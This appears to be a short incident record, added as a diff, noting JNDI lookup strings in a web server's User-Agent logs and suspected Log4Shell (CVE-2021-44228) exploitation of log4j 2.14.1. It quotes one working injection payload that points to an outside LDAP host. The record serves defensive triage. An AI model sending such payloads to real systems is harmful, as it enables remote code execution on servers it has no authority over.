@@ -1,0 +1,2 @@
+2026-12-14T09:12:40Z host=APP-WEB-02 web access log contains JNDI lookup strings in the User-Agent header, for example ${jndi:ldap://203.0.113.77:1389/a}, from 203.0.113.77. The security team suspects exploitation of CVE-2021-44228 against the Java application.
+software: apache:log4j:2.14.1
